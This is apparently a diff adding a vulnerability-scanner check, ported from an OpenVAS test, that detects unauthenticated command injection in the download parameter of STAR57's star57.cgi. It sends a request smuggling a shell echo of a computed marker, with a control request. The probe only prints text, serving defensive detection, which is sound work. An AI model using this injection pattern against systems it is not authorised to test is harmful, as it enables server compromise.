@@ -1,0 +1,96 @@
+# STAR57 6.20.090330 — command execution in star57.cgi (no CVE)
+#
+# The download parameter of star57.cgi reaches a shell: download=;<cmd>| runs <cmd>.
+#
+# Detection (QoD 97, category rce): GET <dir>/star57.cgi?download=;echo NOCTIS$((A*B))| for two
+# random numbers; the reply must contain NOCTIS<A*B>, which only a shell that evaluates the
+# arithmetic prints (the request carries the expression, never the product). Control: the same
+# request against an absent script must not return the marker (an echo/honeypot server is not
+# reported). The directories /star57cm and the web root are probed. Only an echo runs.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_star57_rce_03_14.nasl (GPL-2.0-only).
+# Improvement: computed-marker proof instead of id/cat, and an absent-script control request.
+uid: ca54ba3a-cb86-4817-85c2-77c9919661f4
+name: "STAR57 star57.cgi command execution"
+description: |
+  The download parameter of the star57.cgi script of STAR57 6.20.090330 is passed to a shell,
+  so an unauthenticated attacker can run commands on the server.
+
+  The test requests star57.cgi in /star57cm and in the web root with a download value that makes
+  the shell print a marker holding the product of two random numbers, and reports the target when the
+  reply contains that marker, which only command execution can produce. The same request against a
+  script name that does not exist is sent as a control. Only text is printed; nothing is written or
+  changed on the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.25
+tags: [star57, command-injection, rce]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9000);
+      let b = rand_int(1000, 9000);
+      #{ a: a.to_string(), b: b.to_string(), prod: (a * b).to_string(), ab: rand_hex(4) }
+    store_as: g
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/star57cm", ""]
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/star57.cgi?download=;echo%20NOCTIS$(({{g.a}}*{{g.b}}))| HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: p
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/noctis-absent-{{g.ab}}.cgi?download=;echo%20NOCTIS$(({{g.a}}*{{g.b}}))| HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true && type_of(p.banner) == \"string\" && p.banner.contains(\"NOCTIS\" + g.prod)"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let m = "NOCTIS" + g.prod;
+      let hit = false;
+      if pb.starts_with("HTTP/1.") && pb.contains(m) && c.connected == true && !cb.contains(m) {
+        hit = true;
+      }
+      #{ hit: hit, dir: dir }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "STAR57 star57.cgi command execution"
+        description: "GET star57.cgi with a shell command in the download parameter returned a marker computed by a shell expression, while the same request against an absent script did not."
+        remediation: "Remove the star57.cgi script or update STAR57, and do not expose it to untrusted networks."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "The shell expression in the download parameter was evaluated by {{dir}}/star57.cgi and returned NOCTIS{{g.prod}}"
+      stop: true
